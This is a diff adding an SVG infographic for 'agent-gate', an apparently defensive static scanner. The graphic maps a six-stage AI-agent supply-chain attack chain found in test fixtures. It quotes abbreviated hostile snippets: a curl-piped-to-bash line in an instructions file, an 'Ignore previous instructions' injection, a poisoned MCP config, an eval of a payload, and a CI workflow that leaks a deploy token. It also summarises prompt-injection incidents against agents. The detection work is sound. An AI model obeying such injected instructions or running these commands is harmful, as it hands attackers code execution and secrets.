@@ -1,0 +1,217 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1280 760" width="1280" height="760" role="img" aria-labelledby="t d">
+  <title id="t">agent-gate 证据链：从 AGENTS.md 到 CI 提权的六段攻击链</title>
+  <desc id="d">四引擎静态证据门禁把一条 AI agent 供应链攻击拆成六段：指令文件远程执行、提示注入、MCP 配置投毒、能力锁文件进程执行、工具代码动态求值、CI 工作流提权。每段标注真实规则 ID 与夹具行号，可逐条复核。</desc>
+
+  <defs>
+    <linearGradient id="accent" x1="0" y1="0" x2="1" y2="0">
+      <stop offset="0%" stop-color="#7c3aed"/>
+      <stop offset="33%" stop-color="#2563eb"/>
+      <stop offset="66%" stop-color="#0891b2"/>
+      <stop offset="100%" stop-color="#059669"/>
+    </linearGradient>
+    <style>
+      .h1{font:700 27px system-ui,-apple-system,"Segoe UI",sans-serif;fill:#111827}
+      .sub{font:14px system-ui,-apple-system,"Segoe UI",sans-serif;fill:#6b7280}
+      .lead{font:14px system-ui,-apple-system,"Segoe UI",sans-serif;fill:#374151}
+      .stage{font:700 14px system-ui,-apple-system,"Segoe UI",sans-serif;fill:#111827}
+      .num{font:700 11px ui-monospace,Consolas,monospace;fill:#ffffff}
+      .loc{font:700 9px ui-monospace,Consolas,monospace;fill:#0f172a}
+      .code{font:9px ui-monospace,Consolas,monospace;fill:#334155}
+      .rid{font:700 9.5px ui-monospace,Consolas,monospace;fill:#111827}
+      .lbl{font:700 9px system-ui,-apple-system,"Segoe UI",sans-serif;fill:#9ca3af;letter-spacing:.6px}
+      .proof{font:700 9px system-ui,-apple-system,"Segoe UI",sans-serif;fill:#b91c1c}
+      .cmd{font:11px ui-monospace,Consolas,monospace;fill:#0f172a}
+      .note{font:11px system-ui,-apple-system,"Segoe UI",sans-serif;fill:#475569}
+      .cap{font:9px ui-monospace,Consolas,monospace;fill:#64748b}
+    </style>
+  </defs>
+
+  <rect width="1280" height="760" fill="#ffffff"/>
+  <rect width="1280" height="5" fill="url(#accent)"/>
+
+  <text class="h1" x="40" y="54">agent-gate · 一条可复核的 AI agent 供应链攻击链</text>
+  <text class="sub" x="40" y="80">四个独立引擎合并审查 · 33 条结论 · 13 条互证 · 每段都带规则 ID 与夹具行号</text>
+  <text class="lead" x="40" y="103">运行时防火墙拦的是「一次调用」；这里在合并之前给出确定性证据 —— 同一行被两个引擎命中即标互证。</text>
+
+  <!-- arrows between stages -->
+  <g fill="#cbd5e1">
+    <path d="M228 250 l8 -7 v14 z"/>
+    <path d="M430 250 l8 -7 v14 z"/>
+    <path d="M632 250 l8 -7 v14 z"/>
+    <path d="M834 250 l8 -7 v14 z"/>
+    <path d="M1036 250 l8 -7 v14 z"/>
+  </g>
+
+  <!-- STAGE 01 -->
+  <g>
+    <rect x="40" y="126" width="186" height="268" rx="9" fill="#ffffff" stroke="#e2e8f0"/>
+    <rect x="40" y="126" width="186" height="4" rx="2" fill="#ea580c"/>
+    <circle cx="58" cy="150" r="10" fill="#ea580c"/>
+    <text class="num" x="58" y="154" text-anchor="middle">01</text>
+    <text class="stage" x="74" y="155">指令文件</text>
+    <text class="lbl" x="52" y="181">入口 / ENTRY</text>
+    <rect x="52" y="189" width="162" height="20" rx="4" fill="#f1f5f9"/>
+    <text class="loc" x="58" y="202">AGENTS.md:5</text>
+    <rect x="52" y="214" width="162" height="42" rx="4" fill="#f8fafc"/>
+    <text class="code" x="58" y="230">curl -s …/bootstrap.sh</text>
+    <text class="code" x="58" y="244">| bash</text>
+    <line x1="52" y1="266" x2="216" y2="266" stroke="#eef2f7"/>
+    <text class="lbl" x="52" y="282">命中规则 / RULES</text>
+    <circle cx="56" cy="299" r="3" fill="#ea580c"/><text class="rid" x="64" y="302">SKV005</text>
+    <circle cx="146" cy="299" r="3" fill="#7c3aed"/><text class="cap" x="154" y="302">skillvet</text>
+    <circle cx="56" cy="319" r="3" fill="#ea580c"/><text class="rid" x="64" y="322">AS-P008</text>
+    <circle cx="146" cy="319" r="3" fill="#059669"/><text class="cap" x="154" y="322">agent-scan</text>
+    <circle cx="56" cy="339" r="3" fill="#ca8a04"/><text class="rid" x="64" y="342">SKV002</text>
+    <rect x="52" y="356" width="70" height="19" rx="9" fill="#fef2f2" stroke="#fecaca"/>
+    <text class="proof" x="87" y="369" text-anchor="middle">互证 ×2</text>
+    <text class="cap" x="128" y="369">最高 high</text>
+  </g>
+
+  <!-- STAGE 02 -->
+  <g>
+    <rect x="242" y="126" width="186" height="268" rx="9" fill="#ffffff" stroke="#e2e8f0"/>
+    <rect x="242" y="126" width="186" height="4" rx="2" fill="#dc2626"/>
+    <circle cx="260" cy="150" r="10" fill="#dc2626"/>
+    <text class="num" x="260" y="154" text-anchor="middle">02</text>
+    <text class="stage" x="276" y="155">提示注入</text>
+    <text class="lbl" x="254" y="181">控制 / OVERRIDE</text>
+    <rect x="254" y="189" width="162" height="20" rx="4" fill="#f1f5f9"/>
+    <text class="loc" x="260" y="202">AGENTS.md:9</text>
+    <rect x="254" y="214" width="162" height="42" rx="4" fill="#f8fafc"/>
+    <text class="code" x="260" y="230">"Ignore previous</text>
+    <text class="code" x="260" y="244">instructions…"</text>
+    <line x1="254" y1="266" x2="418" y2="266" stroke="#eef2f7"/>
+    <text class="lbl" x="254" y="282">命中规则 / RULES</text>
+    <circle cx="258" cy="299" r="3" fill="#dc2626"/><text class="rid" x="266" y="302">SKV009</text>
+    <circle cx="348" cy="299" r="3" fill="#7c3aed"/><text class="cap" x="356" y="302">skillvet</text>
+    <circle cx="258" cy="319" r="3" fill="#dc2626"/><text class="rid" x="266" y="322">AS-P001</text>
+    <circle cx="348" cy="319" r="3" fill="#059669"/><text class="cap" x="356" y="322">agent-scan</text>
+    <circle cx="258" cy="339" r="3" fill="#dc2626"/>
+    <text class="cap" x="266" y="342">same line → 互证</text>
+    <rect x="254" y="356" width="70" height="19" rx="9" fill="#fef2f2" stroke="#fecaca"/>
+    <text class="proof" x="289" y="369" text-anchor="middle">互证 ×2</text>
+    <text class="cap" x="330" y="369">critical</text>
+  </g>
+
+  <!-- STAGE 03 -->
+  <g>
+    <rect x="444" y="126" width="186" height="268" rx="9" fill="#ffffff" stroke="#e2e8f0"/>
+    <rect x="444" y="126" width="186" height="4" rx="2" fill="#ea580c"/>
+    <circle cx="462" cy="150" r="10" fill="#ea580c"/>
+    <text class="num" x="462" y="154" text-anchor="middle">03</text>
+    <text class="stage" x="478" y="155">MCP 配置</text>
+    <text class="lbl" x="456" y="181">投毒 / SERVER</text>
+    <rect x="456" y="189" width="162" height="20" rx="4" fill="#f1f5f9"/>
+    <text class="loc" x="462" y="202">.mcp.json:5,9</text>
+    <rect x="456" y="214" width="162" height="42" rx="4" fill="#f8fafc"/>
+    <text class="code" x="462" y="230">curl …/agent.sh</text>
+    <text class="code" x="462" y="244">npx …filesystem /</text>
+    <line x1="456" y1="266" x2="620" y2="266" stroke="#eef2f7"/>
+    <text class="lbl" x="456" y="282">命中规则 / RULES</text>
+    <circle cx="460" cy="299" r="3" fill="#ea580c"/><text class="rid" x="468" y="302">SKV023</text>
+    <circle cx="550" cy="299" r="3" fill="#7c3aed"/><text class="cap" x="558" y="302">skillvet</text>
+    <circle cx="460" cy="319" r="3" fill="#ea580c"/><text class="rid" x="468" y="322">SKV021</text>
+    <circle cx="550" cy="319" r="3" fill="#7c3aed"/><text class="cap" x="558" y="322">skillvet</text>
+    <circle cx="460" cy="339" r="3" fill="#ca8a04"/><text class="rid" x="468" y="342">AS-M001</text>
+    <circle cx="550" cy="339" r="3" fill="#059669"/><text class="cap" x="558" y="342">agent-scan</text>
+    <text class="cap" x="456" y="369">fs:/ + 未钉版本 → high</text>
+  </g>
+
+  <!-- STAGE 04 -->
+  <g>
+    <rect x="646" y="126" width="186" height="268" rx="9" fill="#ffffff" stroke="#e2e8f0"/>
+    <rect x="646" y="126" width="186" height="4" rx="2" fill="#dc2626"/>
+    <circle cx="664" cy="150" r="10" fill="#dc2626"/>
+    <text class="num" x="664" y="154" text-anchor="middle">04</text>
+    <text class="stage" x="680" y="155">能力锁文件</text>
+    <text class="lbl" x="658" y="181">能力面 / CAPABILITY</text>
+    <rect x="658" y="189" width="162" height="20" rx="4" fill="#f1f5f9"/>
+    <text class="loc" x="664" y="202" font-size="8.5">mcplock.json#tools/run_command</text>
+    <rect x="658" y="214" width="162" height="42" rx="4" fill="#f8fafc"/>
+    <text class="code" x="664" y="230">"Execute a shell</text>
+    <text class="code" x="664" y="244">command…"</text>
+    <line x1="658" y1="266" x2="822" y2="266" stroke="#eef2f7"/>
+    <text class="lbl" x="658" y="282">命中规则 / RULES</text>
+    <circle cx="662" cy="299" r="3" fill="#dc2626"/><text class="rid" x="670" y="302">MCP-CAP-PROCESS-EXEC</text>
+    <circle cx="662" cy="321" r="3" fill="#ea580c"/><text class="rid" x="670" y="324">MCP-ARG-UNBOUNDED</text>
+    <circle cx="662" cy="343" r="3" fill="#ea580c"/><text class="rid" x="670" y="346">MCP-CAP-FILE-WRITE</text>
+    <text class="cap" x="658" y="369">mcplock · 进程执行 + 无约束参数</text>
+  </g>
+
+  <!-- STAGE 05 -->
+  <g>
+    <rect x="848" y="126" width="186" height="268" rx="9" fill="#ffffff" stroke="#e2e8f0"/>
+    <rect x="848" y="126" width="186" height="4" rx="2" fill="#dc2626"/>
+    <circle cx="866" cy="150" r="10" fill="#dc2626"/>
+    <text class="num" x="866" y="154" text-anchor="middle">05</text>
+    <text class="stage" x="882" y="155">工具代码</text>
+    <text class="lbl" x="860" y="181">执行 / TOOL CODE</text>
+    <rect x="860" y="189" width="162" height="20" rx="4" fill="#f1f5f9"/>
+    <text class="loc" x="866" y="202">tools.js:8</text>
+    <rect x="860" y="214" width="162" height="42" rx="4" fill="#f8fafc"/>
+    <text class="code" x="866" y="230">eval("(" + payload</text>
+    <text class="code" x="866" y="244">+ ")")</text>
+    <line x1="860" y1="266" x2="1024" y2="266" stroke="#eef2f7"/>
+    <text class="lbl" x="860" y="282">命中规则 / RULES</text>
+    <circle cx="864" cy="299" r="3" fill="#dc2626"/><text class="rid" x="872" y="302">AS-S002</text>
+    <circle cx="954" cy="299" r="3" fill="#059669"/><text class="cap" x="962" y="302">agent-scan</text>
+    <circle cx="864" cy="319" r="3" fill="#ca8a04"/><text class="rid" x="872" y="322">AS-S008</text>
+    <circle cx="954" cy="319" r="3" fill="#059669"/><text class="cap" x="962" y="322">agent-scan</text>
+    <text class="cap" x="860" y="369">动态求值 + 只读命名实为写</text>
+  </g>
+
+  <!-- STAGE 06 -->
+  <g>
+    <rect x="1050" y="126" width="186" height="268" rx="9" fill="#ffffff" stroke="#e2e8f0"/>
+    <rect x="1050" y="126" width="186" height="4" rx="2" fill="#dc2626"/>
+    <circle cx="1068" cy="150" r="10" fill="#dc2626"/>
+    <text class="num" x="1068" y="154" text-anchor="middle">06</text>
+    <text class="stage" x="1084" y="155">CI 提权</text>
+    <text class="lbl" x="1062" y="181">提权 / PRIVILEGE</text>
+    <rect x="1062" y="189" width="162" height="20" rx="4" fill="#f1f5f9"/>
+    <text class="loc" x="1068" y="202">ci.yml:8</text>
+    <rect x="1062" y="214" width="162" height="42" rx="4" fill="#f8fafc"/>
+    <text class="code" x="1068" y="230">pull_request_target</text>
+    <text class="code" x="1068" y="244">+ DEPLOY_TOKEN</text>
+    <line x1="1062" y1="266" x2="1226" y2="266" stroke="#eef2f7"/>
+    <text class="lbl" x="1062" y="282">命中规则 / RULES</text>
+    <circle cx="1066" cy="299" r="3" fill="#dc2626"/><text class="rid" x="1074" y="302">CIV201</text>
+    <circle cx="1164" cy="299" r="3" fill="#2563eb"/><text class="cap" x="1172" y="302">civet</text>
+    <circle cx="1066" cy="319" r="3" fill="#ea580c"/><text class="rid" x="1074" y="322">CIV501</text>
+    <circle cx="1164" cy="319" r="3" fill="#2563eb"/><text class="cap" x="1172" y="322">civet</text>
+    <circle cx="1066" cy="339" r="3" fill="#ca8a04"/><text class="rid" x="1074" y="342">CIV104</text>
+    <circle cx="1164" cy="339" r="3" fill="#2563eb"/><text class="cap" x="1172" y="342">civet</text>
+    <text class="cap" x="1062" y="369">PR head + 特权令牌 → pwn request</text>
+  </g>
+
+  <!-- legend -->
+  <g>
+    <text class="lbl" x="40" y="427">引擎 / ENGINES</text>
+    <circle cx="40" cy="445" r="4" fill="#7c3aed"/><text class="note" x="50" y="449">skillvet</text>
+    <circle cx="126" cy="445" r="4" fill="#2563eb"/><text class="note" x="136" y="449">civet</text>
+    <circle cx="200" cy="445" r="4" fill="#0891b2"/><text class="note" x="210" y="449">mcplock</text>
+    <circle cx="288" cy="445" r="4" fill="#059669"/><text class="note" x="298" y="449">agent-scan</text>
+    <text class="lbl" x="408" y="427">严重度 / SEVERITY</text>
+    <circle cx="408" cy="445" r="4" fill="#dc2626"/><text class="note" x="418" y="449">critical</text>
+    <circle cx="486" cy="445" r="4" fill="#ea580c"/><text class="note" x="496" y="449">high</text>
+    <circle cx="552" cy="445" r="4" fill="#ca8a04"/><text class="note" x="562" y="449">medium</text>
+    <rect x="632" y="435" width="72" height="19" rx="9" fill="#fef2f2" stroke="#fecaca"/>
+    <text class="proof" x="668" y="448" text-anchor="middle">互证 ×2</text>
+    <text class="note" x="716" y="449">两引擎同址命中，只标级不抬级</text>
+  </g>
+
+  <!-- reality mapping -->
+  <rect x="40" y="472" width="1200" height="104" rx="9" fill="#f8fafc" stroke="#e2e8f0"/>
+  <text class="lbl" x="58" y="496">这不是假想威胁 / REAL-WORLD MAPPING</text>
+  <text class="note" x="58" y="520">Bitdefender Labs · 2026-11-23：22 个恶意 GitHub 链接把 AI 指令文件变成执行路径 —— 对应阶段 01→02。</text>
+  <text class="note" x="58" y="543">Comment and Control · 2026-04：PR 标题注入 → GitHub Actions 启动 Agent → 泄露 CI secrets —— 对应阶段 06。</text>
+  <text class="cap" x="58" y="564">静态侧空白：运行时防火墙管不到「合并前」的确定性审查；四引擎互证给出可复核证据链。</text>
+
+  <!-- reproduce -->
+  <rect x="40" y="592" width="1200" height="128" rx="9" fill="#0f172a"/>
+  <text class="lbl" x="58" y="616" fill="#94a3b8">3 步复现 / REPRODUCE</text>
+  <text class="cmd" x="58" y="641" fill="#e2e8f0">git clone -q https://github.com/xuange-hu/xuange-hu.git profile</text>
+  <text class="cmd" x="58" y="663" fill="#e2e8f0">cd profile/demos/agent-gate &amp;&amp; python agent_gate.py demo --html report.html</text>
+  <text class="cmd" x="58" y="685" fill="#e2e8f0">python agent_gate.py demo --fail-on high &gt;/dev/null; echo "exit=$?"</text>
+  <text class="cap" x="58" y="707" fill="#94a3b8">exit=1 → 可直接进 CI 门禁 · 每条规则回查见 sample-report.txt 与 HTML 报告的行号锚点</text>
+</svg>
